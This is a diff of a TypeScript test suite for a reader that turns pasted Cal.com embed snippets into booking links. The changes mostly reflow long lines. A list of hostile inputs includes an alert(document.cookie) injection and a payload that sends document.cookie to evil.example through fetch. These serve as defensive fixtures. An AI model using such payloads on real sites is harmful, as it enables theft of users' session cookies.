@@ -44,7 +44,11 @@ function code({
   ns = '30min',
   calLink = 'harbour/intro',
   config = { layout: 'month_view', useSlotsViewOnSmallScreen: 'true' },
-  ui = { cssVarsPerTheme: { light: { 'cal-brand': '#292929' }, dark: { 'cal-brand': '#fafafa' } }, hideEventTypeDetails: false, layout: 'month_view' },
+  ui = {
+    cssVarsPerTheme: { light: { 'cal-brand': '#292929' }, dark: { 'cal-brand': '#fafafa' } },
+    hideEventTypeDetails: false,
+    layout: 'month_view'
+  },
   origin = 'https://cal.com',
   loader = LOADER(),
   after = ''
@@ -106,7 +110,10 @@ const READ: Array<[paste: string, src: string]> = [
   [`${LINK}?theme=dark&theme=light&layout=week_view&layout=week_view`, `${LINK}?layout=week_view`],
   // Cal.com's own code: the ui call's settings win over the inline call's config, and its brand colors are left out.
   [code(), `${LINK}?layout=month_view`],
-  [code({ ui: { theme: 'dark', hideEventTypeDetails: true, layout: 'week_view' } }), `${LINK}?theme=dark&layout=week_view&hideEventTypeDetails=true`],
+  [
+    code({ ui: { theme: 'dark', hideEventTypeDetails: true, layout: 'week_view' } }),
+    `${LINK}?theme=dark&layout=week_view&hideEventTypeDetails=true`
+  ],
   [code({ config: { theme: 'light', hideEventTypeDetails: 'true' }, ui: { hideEventTypeDetails: false } }), `${LINK}?theme=light`],
   [code({ ns: 'intro', config: {}, ui: {} }), LINK],
   [code({ ns: '', config: { layout: 'column_view' }, ui: {}, origin: 'https://app.cal.com' }), `${LINK}?layout=column_view`],
@@ -127,7 +134,10 @@ const HOSTILE = [
   // Anything that would compute a value, or run as a statement of its own.
   code({ after: '\n  alert(document.cookie);' }),
   code({ after: '\n  Cal.ns["30min"]("on", { action: "bookingSuccessful", callback: function () {} });' }),
-  code().replace('"layout":"month_view"', '"layout":(function () { fetch("https://evil.example/" + document.cookie); return "month_view"; })()'),
+  code().replace(
+    '"layout":"month_view"',
+    '"layout":(function () { fetch("https://evil.example/" + document.cookie); return "month_view"; })()'
+  ),
   code().replace('calLink: "harbour/intro"', 'calLink: location.hash.slice(1)'),
   code().replace('calLink: "harbour/intro"', 'calLink: `harbour/intro`'),
   code().replace('calLink: "harbour/intro"', 'calLink: "harbour/" + "intro"'),
@@ -188,7 +198,10 @@ describe('Cal.com in both embed readers', () => {
   beforeAll(async () => {
     dir = realpathSync(mkdtempSync(join(tmpdir(), 'so-calcom-reader-')));
     writeFileSync(join(dir, 'package.json'), '{"type":"module"}');
-    writeFileSync(join(dir, EMBED_HELPER_FILE), generateProject(withEmbed(blank(), LINK).state).get(`${RUNTIME_DIR}/${EMBED_HELPER_FILE}`)!);
+    writeFileSync(
+      join(dir, EMBED_HELPER_FILE),
+      generateProject(withEmbed(blank(), LINK).state).get(`${RUNTIME_DIR}/${EMBED_HELPER_FILE}`)!
+    );
     site = await import(pathToFileURL(join(dir, EMBED_HELPER_FILE)).href);
   });
   afterAll(() => rmSync(dir, { recursive: true, force: true }));
